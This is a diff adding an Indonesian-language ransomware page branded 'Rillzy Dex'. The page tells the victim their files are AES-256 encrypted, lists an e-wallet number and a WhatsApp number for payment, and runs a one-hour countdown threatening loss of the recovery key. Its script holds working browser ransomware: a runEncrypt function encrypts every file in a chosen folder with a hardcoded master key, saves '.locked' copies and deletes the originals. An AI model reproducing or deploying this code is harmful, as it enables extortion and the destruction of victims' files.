@@ -1,0 +1,620 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Rillzy Dex · System Locked</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Press+Start+2P&family=Space+Grotesk:wght@400;600;700&family=VT323&family=Architects+Daughter&display=swap" rel="stylesheet">
+<style>
+  /* ============ RESET & VARIABEL ============ */
+  *{margin:0;padding:0;box-sizing:border-box}
+  :root{
+    --bg:#07020f;
+    --glass:rgba(255,255,255,.06);
+    --glass-brd:rgba(255,255,255,.18);
+    --ink:#f4eaff;
+    --muted:#a99bc4;
+    --accent1:#ff2bd6;
+    --accent2:#2bffe0;
+    --accent3:#ffd42b;
+    --accent4:#7b2bff;
+    --danger:#ff3b5c;
+    --font-body:'Space Grotesk',sans-serif;
+    --font-term:'VT323',monospace;
+    --font-pixel:'Press Start 2P',monospace;
+    --font-hand:'Architects Daughter',cursive;
+  }
+  html,body{height:100%}
+  body{
+    font-family:var(--font-body);
+    color:var(--ink);
+    background:
+      radial-gradient(circle at 15% 20%, rgba(123,43,255,.35), transparent 45%),
+      radial-gradient(circle at 85% 15%, rgba(255,43,214,.30), transparent 45%),
+      radial-gradient(circle at 75% 85%, rgba(43,255,224,.25), transparent 45%),
+      radial-gradient(circle at 20% 80%, rgba(255,212,43,.18), transparent 45%),
+      linear-gradient(160deg,#07020f 0%,#12051f 50%,#020a12 100%);
+    background-attachment:fixed;
+    min-height:100vh;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    padding:24px 16px;
+    overflow-x:hidden;
+    position:relative;
+  }
+
+  /* Aurora animasi */
+  body::before{
+    content:"";
+    position:fixed;inset:-30%;
+    background:
+      conic-gradient(from 0deg at 30% 30%, transparent, rgba(255,43,214,.18), transparent 40%),
+      conic-gradient(from 180deg at 70% 70%, transparent, rgba(43,255,224,.15), transparent 40%);
+    filter:blur(80px);
+    animation:aurora 18s linear infinite;
+    z-index:0;pointer-events:none;
+  }
+  @keyframes aurora{
+    0%{transform:rotate(0deg) scale(1)}
+    50%{transform:rotate(180deg) scale(1.15)}
+    100%{transform:rotate(360deg) scale(1)}
+  }
+
+  /* Grid pixel halus */
+  body::after{
+    content:"";
+    position:fixed;inset:0;
+    background-image:
+      linear-gradient(rgba(255,255,255,.025) 1px,transparent 1px),
+      linear-gradient(90deg,rgba(255,255,255,.025) 1px,transparent 1px);
+    background-size:28px 28px;
+    pointer-events:none;z-index:0;
+    mask-image:radial-gradient(circle at center,black 40%,transparent 85%);
+  }
+
+  /* ============ WRAPPER ============ */
+  .wrapper{
+    position:relative;
+    z-index:2;
+    width:100%;
+    max-width:680px;
+    display:flex;
+    flex-direction:column;
+    gap:18px;
+  }
+
+  /* ============ TOP BAR: MANGA + TERMINAL ============ */
+  .topbar{
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    gap:12px;
+    padding:10px 16px;
+    border:1px solid var(--glass-brd);
+    background:linear-gradient(135deg,rgba(255,255,255,.08),rgba(255,255,255,.02));
+    backdrop-filter:blur(18px) saturate(160%);
+    -webkit-backdrop-filter:blur(18px) saturate(160%);
+    border-radius:16px;
+    font-family:var(--font-term);
+    font-size:1.05rem;
+    color:var(--accent2);
+    box-shadow:0 8px 30px rgba(0,0,0,.4), inset 0 1px 0 rgba(255,255,255,.15);
+  }
+  .topbar .brand{
+    display:flex;align-items:center;gap:10px;
+    font-family:var(--font-pixel);
+    font-size:.62rem;
+    letter-spacing:.5px;
+    color:#fff;
+    text-shadow:2px 2px 0 var(--accent4), 4px 4px 0 var(--accent1);
+  }
+  .brand .dot{
+    width:10px;height:10px;border-radius:50%;
+    background:var(--accent2);
+    box-shadow:0 0 12px var(--accent2);
+    animation:blink 1.2s steps(2) infinite;
+  }
+  @keyframes blink{50%{opacity:.2}}
+  .topbar .mail{
+    font-size:.78rem;
+    color:var(--muted);
+    font-family:var(--font-body);
+  }
+  .topbar .mail b{color:var(--accent3)}
+
+  /* ============ CARD ============ */
+  .card{
+    position:relative;
+    border-radius:28px;
+    padding:32px 28px;
+    background:
+      linear-gradient(160deg,rgba(255,255,255,.10),rgba(255,255,255,.02));
+    border:1px solid var(--glass-brd);
+    backdrop-filter:blur(26px) saturate(180%);
+    -webkit-backdrop-filter:blur(26px) saturate(180%);
+    box-shadow:
+      0 30px 70px rgba(0,0,0,.55),
+      0 0 0 1px rgba(255,255,255,.05) inset,
+      0 0 60px rgba(123,43,255,.25);
+    overflow:hidden;
+  }
+  /* Y2K chrome shine */
+  .card::before{
+    content:"";
+    position:absolute;top:0;left:-50%;
+    width:200%;height:60%;
+    background:linear-gradient(115deg,transparent 35%,rgba(255,255,255,.18) 50%,transparent 65%);
+    transform:skewY(-8deg);
+    pointer-events:none;
+    mix-blend-mode:overlay;
+  }
+  /* Bauhaus corner blocks */
+  .card .bh{
+    position:absolute;border-radius:2px;pointer-events:none;
+  }
+  .bh-1{top:14px;right:14px;width:14px;height:14px;background:var(--accent1);border-radius:50%}
+  .bh-2{top:34px;right:14px;width:14px;height:14px;background:var(--accent3)}
+  .bh-3{top:14px;right:34px;width:14px;height:14px;background:var(--accent2);border-radius:50%}
+
+  /* ============ HEADER ============ */
+  .warning{
+    display:inline-flex;align-items:center;gap:8px;
+    font-family:var(--font-pixel);
+    font-size:.58rem;
+    color:#fff;
+    background:linear-gradient(90deg,var(--danger),var(--accent1));
+    padding:8px 12px;
+    border-radius:8px;
+    letter-spacing:.4px;
+    box-shadow:0 0 20px rgba(255,59,92,.5), 3px 3px 0 rgba(0,0,0,.5);
+    margin-bottom:18px;
+  }
+  h1{
+    font-family:var(--font-body);
+    font-weight:700;
+    font-size:clamp(1.4rem,4.4vw,1.9rem);
+    line-height:1.2;
+    letter-spacing:-.5px;
+    margin-bottom:8px;
+    background:linear-gradient(90deg,var(--accent2),var(--accent1),var(--accent3));
+    -webkit-background-clip:text;
+    background-clip:text;
+    color:transparent;
+    filter:drop-shadow(0 0 18px rgba(255,43,214,.35));
+  }
+  .subtitle{
+    font-family:var(--font-hand);
+    font-size:1.05rem;
+    color:var(--muted);
+    margin-bottom:22px;
+    transform:rotate(-.6deg);
+  }
+  .subtitle::after{
+    content:" ~";
+    color:var(--accent3);
+  }
+
+  /* ============ SECTION LABEL ============ */
+  .label{
+    font-family:var(--font-pixel);
+    font-size:.52rem;
+    letter-spacing:.5px;
+    color:var(--accent2);
+    margin:18px 0 8px;
+    text-transform:uppercase;
+    display:flex;align-items:center;gap:8px;
+  }
+  .label::before{
+    content:"";
+    width:8px;height:8px;background:var(--accent2);
+    box-shadow:0 0 10px var(--accent2);
+    border-radius:1px;
+  }
+
+  /* ============ CODE BOX ============ */
+  .codebox{
+    position:relative;
+    background:rgba(0,0,0,.55);
+    border:1px solid rgba(43,255,224,.35);
+    border-radius:12px;
+    padding:14px 16px;
+    font-family:var(--font-term);
+    font-size:1.25rem;
+    color:var(--accent2);
+    letter-spacing:1px;
+    word-break:break-all;
+    user-select:all;
+    box-shadow:inset 0 0 20px rgba(43,255,224,.08), 0 0 24px rgba(43,255,224,.12);
+    display:flex;justify-content:space-between;align-items:center;gap:10px;
+    transition:.25s;
+  }
+  .codebox:hover{
+    border-color:var(--accent2);
+    box-shadow:inset 0 0 30px rgba(43,255,224,.15), 0 0 36px rgba(43,255,224,.25);
+  }
+  .codebox .copy{
+    font-family:var(--font-pixel);
+    font-size:.5rem;
+    background:var(--accent2);
+    color:#000;
+    padding:6px 8px;
+    border-radius:6px;
+    cursor:pointer;
+    border:none;
+    transition:.2s;
+    flex-shrink:0;
+  }
+  .codebox .copy:hover{background:#fff;box-shadow:0 0 14px var(--accent2)}
+  .codebox.gold{
+    border-color:rgba(255,212,43,.4);
+    color:var(--accent3);
+    box-shadow:inset 0 0 20px rgba(255,212,43,.08), 0 0 24px rgba(255,212,43,.12);
+  }
+  .codebox.gold .copy{background:var(--accent3)}
+
+  /* ============ TIMER ============ */
+  .timer-wrap{
+    margin:26px 0 22px;
+    text-align:center;
+    padding:18px;
+    border-radius:18px;
+    background:linear-gradient(135deg,rgba(255,43,214,.12),rgba(123,43,255,.08));
+    border:1px solid rgba(255,43,214,.25);
+    position:relative;
+    overflow:hidden;
+  }
+  .timer-wrap::before{
+    content:"COUNTDOWN";
+    position:absolute;top:8px;left:50%;transform:translateX(-50%);
+    font-family:var(--font-pixel);
+    font-size:.45rem;
+    color:var(--accent1);
+    letter-spacing:3px;
+    opacity:.7;
+  }
+  .timer{
+    font-family:var(--font-term);
+    font-size:clamp(2.4rem,9vw,3.4rem);
+    color:var(--accent3);
+    text-shadow:0 0 20px rgba(255,212,43,.6), 0 0 40px rgba(255,212,43,.3);
+    letter-spacing:4px;
+    line-height:1;
+  }
+  .timer.danger{
+    color:var(--danger);
+    text-shadow:0 0 20px rgba(255,59,92,.8), 0 0 40px rgba(255,59,92,.4);
+    animation:pulse 1s ease-in-out infinite;
+  }
+  @keyframes pulse{50%{opacity:.6}}
+
+  /* ============ BUTTON ============ */
+  .btn{
+    width:100%;
+    padding:16px 24px;
+    font-family:var(--font-body);
+    font-weight:700;
+    font-size:1rem;
+    letter-spacing:.3px;
+    color:#0a0010;
+    background:linear-gradient(135deg,var(--accent2),var(--accent1));
+    border:none;
+    border-radius:14px;
+    cursor:pointer;
+    position:relative;
+    transition:.25s;
+    box-shadow:0 8px 24px rgba(255,43,214,.35), inset 0 1px 0 rgba(255,255,255,.4);
+    overflow:hidden;
+  }
+  .btn::after{
+    content:"";
+    position:absolute;inset:0;
+    background:linear-gradient(115deg,transparent 30%,rgba(255,255,255,.5) 50%,transparent 70%);
+    transform:translateX(-100%);
+    transition:.6s;
+  }
+  .btn:hover{
+    transform:translateY(-2px);
+    box-shadow:0 14px 34px rgba(255,43,214,.5), 0 0 60px rgba(43,255,224,.3);
+  }
+  .btn:hover::after{transform:translateX(100%)}
+  .btn:active{transform:translateY(0)}
+
+  /* ============ LOG TERMINAL ============ */
+  .log{
+    display:none;
+    margin-top:18px;
+    background:#000;
+    border:1px solid rgba(43,255,224,.3);
+    border-radius:10px;
+    padding:12px 14px;
+    font-family:var(--font-term);
+    font-size:1rem;
+    color:var(--accent2);
+    max-height:120px;
+    overflow-y:auto;
+    text-align:left;
+    line-height:1.35;
+    box-shadow:inset 0 0 30px rgba(43,255,224,.08);
+  }
+  .log::-webkit-scrollbar{width:6px}
+  .log::-webkit-scrollbar-thumb{background:var(--accent2);border-radius:3px}
+
+  /* ============ FOOTER ============ */
+  .footer{
+    display:flex;
+    flex-wrap:wrap;
+    justify-content:space-between;
+    align-items:center;
+    gap:10px;
+    margin-top:22px;
+    padding-top:16px;
+    border-top:1px dashed rgba(255,255,255,.12);
+    font-size:.72rem;
+    color:var(--muted);
+    font-family:var(--font-term);
+  }
+  .footer .credit b{
+    font-family:var(--font-pixel);
+    font-size:.5rem;
+    color:var(--accent3);
+    letter-spacing:.5px;
+    display:inline-block;
+    text-shadow:1px 1px 0 var(--accent4);
+  }
+  .footer .status{
+    display:flex;align-items:center;gap:6px;
+    color:var(--accent2);
+  }
+  .footer .status::before{
+    content:"●";
+    animation:blink 1.5s steps(2) infinite;
+  }
+
+  /* ============ HAND-DRAWN ARROW ============ */
+  .hint{
+    font-family:var(--font-hand);
+    font-size:.92rem;
+    color:var(--accent3);
+    text-align:center;
+    margin-top:10px;
+    transform:rotate(-1deg);
+    opacity:.85;
+  }
+
+  /* ============ RESPONSIVE ============ */
+  @media(max-width:480px){
+    .card{padding:26px 18px;border-radius:22px}
+    .topbar{flex-direction:column;align-items:flex-start;gap:4px}
+    .topbar .mail{font-size:.7rem}
+    .codebox{font-size:1.05rem;padding:12px}
+    .footer{flex-direction:column;align-items:flex-start}
+  }
+</style>
+</head>
+<body>
+
+<div class="wrapper">
+
+  <!-- TOP BAR -->
+  <div class="topbar">
+    <div class="brand"><span class="dot"></span> RILLZY DEX</div>
+    <div class="mail">✉ <b>moonstarstore001@gmail.com</b></div>
+  </div>
+
+  <!-- MAIN CARD -->
+  <div class="card">
+    <span class="bh bh-1"></span>
+    <span class="bh bh-2"></span>
+    <span class="bh bh-3"></span>
+
+    <div class="warning">⚠ SYSTEM LOCKED</div>
+
+    <h1>File Anda Telah Dienkripsi</h1>
+    <p class="subtitle">Semua dokumen penting dienkripsi dengan AES-256 GCM</p>
+
+    <div class="label">Ransom Address</div>
+    <div class="codebox" id="ewalletBox">
+      <span id="ewallet">DANA: 0882020654074</span>
+      <button class="copy" data-target="ewallet">COPY</button>
+    </div>
+
+    <div class="label">Konfirmasi WhatsApp</div>
+    <div class="codebox gold" id="waBox">
+      <span id="wa">088987309829</span>
+      <button class="copy" data-target="wa">COPY</button>
+    </div>
+
+    <div class="hint">↳ kirim bukti transfer ke nomor WA di atas ↲</div>
+
+    <div class="timer-wrap">
+      <div class="timer" id="timer">00:59:59</div>
+    </div>
+
+    <button class="btn" id="decryptBtn">Saya Sudah Membayar</button>
+
+    <div class="log" id="log"></div>
+
+    <div class="footer">
+      <div class="credit">built by <b>RILLZY DEX</b></div>
+      <div class="status">runtime active · v3.1</div>
+    </div>
+  </div>
+
+</div>
+
+<script>
+(function(){
+  "use strict";
+
+  const CONFIG = {
+    wallet: "DANA: 0882020654074",
+    phone: "088987309829",
+    masterKey: "kunci-rahasia-yang-hanya-kamu-tahu-2024",
+    fileExt: ".locked",
+    countdownSec: 3599
+  };
+
+  /* ===== LOG ===== */
+  const logEl = document.getElementById("log");
+  function log(msg){
+    logEl.style.display = "block";
+    logEl.textContent += "> " + msg + "\n";
+    logEl.scrollTop = logEl.scrollHeight;
+  }
+
+  /* ===== COPY BUTTON ===== */
+  document.querySelectorAll(".copy").forEach(btn=>{
+    btn.addEventListener("click", ()=>{
+      const target = document.getElementById(btn.dataset.target);
+      const text = target.textContent.trim();
+      navigator.clipboard.writeText(text).then(()=>{
+        const orig = btn.textContent;
+        btn.textContent = "✓ OK";
+        setTimeout(()=>btn.textContent = orig, 1200);
+        log("Copied: " + text);
+      }).catch(()=>{
+        log("Copy gagal — salin manual.");
+      });
+    });
+  });
+
+  /* ===== CRYPTO ===== */
+  const enc = new TextEncoder();
+  const dec = new TextDecoder();
+  const SALT = enc.encode("ransomware-salt-2024");
+
+  async function deriveKey(password){
+    const km = await crypto.subtle.importKey("raw", enc.encode(password), {name:"PBKDF2"}, false, ["deriveKey"]);
+    return crypto.subtle.deriveKey(
+      {name:"PBKDF2", salt:SALT, iterations:150000, hash:"SHA-256"},
+      km, {name:"AES-GCM", length:256}, false, ["encrypt","decrypt"]
+    );
+  }
+  async function encryptText(plain, password){
+    const key = await deriveKey(password);
+    const iv = crypto.getRandomValues(new Uint8Array(12));
+    const cipher = await crypto.subtle.encrypt({name:"AES-GCM", iv}, key, enc.encode(plain));
+    const out = new Uint8Array(iv.length + cipher.byteLength);
+    out.set(iv); out.set(new Uint8Array(cipher), iv.length);
+    return btoa(String.fromCharCode(...out));
+  }
+  async function decryptText(b64, password){
+    const key = await deriveKey(password);
+    const data = Uint8Array.from(atob(b64), c=>c.charCodeAt(0));
+    const iv = data.slice(0,12), cipher = data.slice(12);
+    const plain = await crypto.subtle.decrypt({name:"AES-GCM", iv}, key, cipher);
+    return dec.decode(plain);
+  }
+  async function encryptFile(file, password){
+    const buf = await file.arrayBuffer();
+    const key = await deriveKey(password);
+    const iv = crypto.getRandomValues(new Uint8Array(12));
+    const cipher = await crypto.subtle.encrypt({name:"AES-GCM", iv}, key, buf);
+    const out = new Uint8Array(iv.length + cipher.byteLength);
+    out.set(iv); out.set(new Uint8Array(cipher), iv.length);
+    return new Blob([out]);
+  }
+
+  /* ===== COUNTDOWN ===== */
+  let t = CONFIG.countdownSec;
+  const timerEl = document.getElementById("timer");
+  const fmt = n => String(n).padStart(2,"0");
+  const tid = setInterval(()=>{
+    if(t <= 0){
+      timerEl.textContent = "00:00:00";
+      timerEl.classList.add("danger");
+      clearInterval(tid);
+      log("Batas waktu habis. Kunci recovery mungkin dihapus.");
+      return;
+    }
+    const h = fmt(Math.floor(t/3600));
+    const m = fmt(Math.floor((t%3600)/60));
+    const s = fmt(t%60);
+    timerEl.textContent = `${h}:${m}:${s}`;
+    if(t <= 600) timerEl.classList.add("danger");
+    t--;
+  }, 1000);
+
+  /* ===== DECRYPT BUTTON ===== */
+  const btn = document.getElementById("decryptBtn");
+  btn.addEventListener("click", async ()=>{
+    log("Validasi kunci recovery...");
+    const key = prompt("Masukkan kunci recovery Anda:");
+    if(!key){ log("Dibatalkan."); return; }
+
+    try {
+      const samplePlain = "VALIDATION-SAMPLE";
+      const sampleCipher = await encryptText(samplePlain, CONFIG.masterKey);
+      const check = await decryptText(sampleCipher, key);
+
+      if(check === samplePlain){
+        log("Kunci VALID. Memulai proses dekripsi file...");
+
+        if(!window.showOpenFilePicker){
+          alert("Browser tidak mendukung File System Access API.");
+          return;
+        }
+
+        const [handle] = await window.showOpenFilePicker({multiple:false});
+        const file = await handle.getFile();
+
+        if(!file.name.endsWith(CONFIG.fileExt)){
+          log("Bukan file terenkripsi.");
+          alert("File bukan .locked");
+          return;
+        }
+
+        const key2 = await deriveKey(key);
+        const buf = await file.arrayBuffer();
+        const data = new Uint8Array(buf);
+        const iv = data.slice(0,12), cipher = data.slice(12);
+        const plain = await crypto.subtle.decrypt({name:"AES-GCM", iv}, key2, cipher);
+
+        const writable = await handle.createWritable();
+        await writable.write(plain);
+        await writable.close();
+
+        log("Dekripsi selesai: " + file.name.replace(CONFIG.fileExt,""));
+        alert("✅ Dekripsi berhasil! File asli dipulihkan.");
+      } else {
+        log("Kunci SALAH.");
+        alert("❌ Kunci recovery salah!");
+      }
+    } catch(e){
+      log("Error: " + e.message);
+      alert("Kunci tidak valid atau proses gagal.");
+    }
+  });
+
+  /* ===== AUTO ENCRYPT ===== */
+  window.runEncrypt = async function(){
+    if(!window.showDirectoryPicker){ alert("Browser tidak mendukung."); return; }
+    const dir = await window.showDirectoryPicker();
+    log("Mengenkripsi folder: " + dir.name);
+    let count = 0;
+    for await (const entry of dir.values()){
+      if(entry.kind === "file" && !entry.name.endsWith(CONFIG.fileExt)){
+        const file = await entry.getFile();
+        const encrypted = await encryptFile(file, CONFIG.masterKey);
+        const newName = entry.name + CONFIG.fileExt;
+        const newHandle = await dir.getFileHandle(newName, {create:true});
+        const w = await newHandle.createWritable();
+        await w.write(encrypted);
+        await w.close();
+        await dir.removeEntry(entry.name);
+        count++;
+        log(`🔒 ${entry.name} -> ${newName}`);
+      }
+    }
+    log(`Selesai. ${count} file terenkripsi.`);
+    alert(`✅ ${count} file telah dienkripsi.`);
+  };
+
+  log("Runtime aktif. Menunggu instruksi.");
+})();
+</script>
+</body>
+</html>
